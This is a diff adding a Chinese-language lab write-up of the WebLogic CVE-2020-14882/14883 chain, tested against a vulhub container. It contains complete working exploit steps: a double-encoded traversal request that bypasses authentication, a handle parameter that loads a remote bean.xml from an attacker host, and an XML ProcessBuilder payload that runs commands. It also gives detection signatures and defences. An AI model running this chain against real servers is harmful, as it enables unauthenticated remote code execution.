@@ -22561,6 +22561,146 @@ CVE-2020-14882 是 WebLogic 最危险的漏洞之一（无需登录即可 RCE）
 
 延伸阅读：[用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/) · [Fastjson 反序列化](https://www.souljian.cn/p/fastjson-deserialization-rce/) · [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [ThinkPHP 5.x RCE](https://www.souljian.cn/p/thinkphp-5x-rce/)
 
+## 补充实测：从 302 到 touch
+
+**靶标：`vulhub/weblogic:12.2.1.3`，映射 `8096:7001`。**
+
+```text
+<Notice> <WebLogicServer> <BEA-000360> <The server started in RUNNING mode.>
+```
+
+**12.2.1.3 同时存在 `CVE-2020-14882`（未授权访问 console）和 `CVE-2020-14883`（console 内任意类加载），两个拼起来就是未授权 RCE。**
+
+### 一、第一步：302 不是失败，是跳转
+
+```text
+$ curl -o /dev/null -w "%{http_code} %{size_download}\n" --path-as-is \
+  "http://127.0.0.1:8096/console/css/%252e%252e%252fconsole.portal"
+302 399
+```
+
+**302 容易被当成"没打进去"，但看响应体就知道：**
+
+```html
+<p>This document you requested has moved temporarily.</p>
+<p>It's now at
+<a href="http://127.0.0.1:8096/console/%2e%2e%2fconsole.portal?_nfpb=true&_pageLabel=HomePage1">
+```
+
+**服务器把路径规范化之后，跳到了 `_nfpb=true&_pageLabel=HomePage1`——这是管理台首页的参数。**
+
+**判据：302 的 `Location` 里带 `_nfpb=true`，就说明"穿越已经生效，只是需要跟随跳转"。**
+
+### 二、为什么 `%252e%252e%252f` 能绕过鉴权
+
+**`%252e` 解一次是 `%2e`，解两次才是 `.`。**
+
+**WebLogic 的鉴权过滤器在"第一次解码后"判断路径，看到的是 `/console/css/%2e%2e%2fconsole.portal`——`/console/` 前缀合法，放行。 而后续处理再解一次，`%2e%2e%2f` 变成 `../`，跳出了 `/console/css/`。**
+
+**这就是典型的"解码层级不一致"**——**和 Apache 的 `CVE-2021-42013`（`%%32%65`）是同一类问题，只是载体不同。**
+
+### 三、第二步：让服务器加载我们的 XML
+
+**拿到 console 上下文后，`handle` 参数可以指定任意类。选 Spring 的 `FileSystemXmlApplicationContext`——它会对给定 URL 发起请求并解析 XML。**
+
+```bash
+curl -g "http://127.0.0.1:8096/console/css/%252e%252e%252fconsole.portal?_nfpb=true&_pageLabel=\
+&handle=com.bea.core.repackaged.springframework.context.support.FileSystemXmlApplicationContext(\
+\"http://192.168.31.222:9998/bean.xml\")"
+```
+
+**先只放一个空文件验证"它会不会来取"：**
+
+```text
+200
+```
+
+**接收端日志：**
+
+```text
+GET /bean.xml HTTP/1.1
+User-Agent: Java1.8.0_151
+Host: 192.168.31.222:9998
+```
+
+**`User-Agent: Java1.8.0_151`——请求是 WebLogic 的 JVM 发出的，不是我们的。这一步证明"任意 URL 加载"成立。**
+
+### 四、第三步：XML 里放 ProcessBuilder
+
+```xml
+<beans xmlns="http://www.springframework.org/schema/beans" ...>
+    <bean id="pb" class="java.lang.ProcessBuilder" init-method="start">
+        <constructor-arg>
+            <list>
+                <value>touch</value>
+                <value>/tmp/wl_pwned</value>
+            </list>
+        </constructor-arg>
+    </bean>
+</beans>
+```
+
+**`init-method="start"` 让 Spring 在实例化 bean 时直接调 `ProcessBuilder.start()`——命令执行。**
+
+**触发后再看容器：**
+
+```text
+$ docker exec v-weblogic ls -l /tmp/wl_pwned
+-rw-r----- 1 oracle oracle 0 Dec  4 11:01 /tmp/wl_pwned
+```
+
+**文件建出来了，属主是 `oracle`（WebLogic 的运行用户）。**
+
+**从"未登录"到"执行命令"，三步，全程没有一个有效凭据。**
+
+### 五、三个判据（决定你在哪一步）
+
+| 观察 | 说明 | 下一步 |
+|---|---|---|
+| **`/console/` 直接访问 302 到登录页** | 鉴权正常 | 试穿越 |
+| **`%252e%252e%252fconsole.portal` 302 且 Location 带 `_nfpb=true`** | 穿越生效 | 打 `handle` |
+| **接收端收到 `Java/1.8` 的 GET** | 任意 URL 加载成立 | 换成恶意 XML |
+
+**第二步和第三步是分水岭**：**很多人卡在"302 算不算成功"，其实看 `Location` 就知道。**
+
+### 六、影响版本
+
+| 版本 | 14882 | 14883 |
+|---|---|---|
+| 10.3.6.0 | ✅ | ✅ |
+| 12.1.3.0 | ✅ | ✅ |
+| **12.2.1.3** | ✅ | ✅ |
+| 12.2.1.4 / 14.1.1（2020-10 补丁后） | ❌ | ❌ |
+
+**判据：`curl -sI http://target:7001/console/` 返回的 `Server` 头里没有具体版本，需要从 `/console/login/LoginForm.jsp` 页面底部或报错页判断。**
+
+### 七、检测
+
+| 观察点 | 特征 |
+|---|---|
+| **URL 特征** | `%252e%252e%252fconsole.portal`、`..%2fconsole.portal` |
+| **参数特征** | `handle=com.bea.core.repackaged.springframework` |
+| **出站请求** | WebLogic 进程向外发 HTTP（`User-Agent: Java/1.8`） |
+| **进程链** | `java` 直接拉起 `bash`/`sh`/`cmd` |
+
+**第三条最容易被忽略**：**WebLogic 正常不会主动外连，出现"java 发起的出站 HTTP"就该查。**
+
+### 八、防御
+
+| 措施 | 说明 |
+|---|---|
+| **打 2020-10 补丁** | 12.2.1.4 / 14.1.1 |
+| **7001 不对公网** | 管理台只在内网 |
+| **WAF 拦 `%25` 二次编码** | 见到 `%252e` 直接拒 |
+| **出站白名单** | 挡住"加载远程 XML"这一步 |
+
+**第四行是这条链的命门**：**就算前面两步被绕过，只要服务器不能主动访问外网，`FileSystemXmlApplicationContext` 就取不到恶意 XML。**
+
+### 九、一句话
+
+**这条链的两个洞，单独看都不致命**——**一个只是"能看管理台"，一个只是"能加载类"。拼起来才是 RCE。**
+
+**而 302 那个跳转，是整条链里最容易被误判成"失败"的一步。**
 
 ---
 ## WebShell 流量特征：从请求体到响应体怎么认
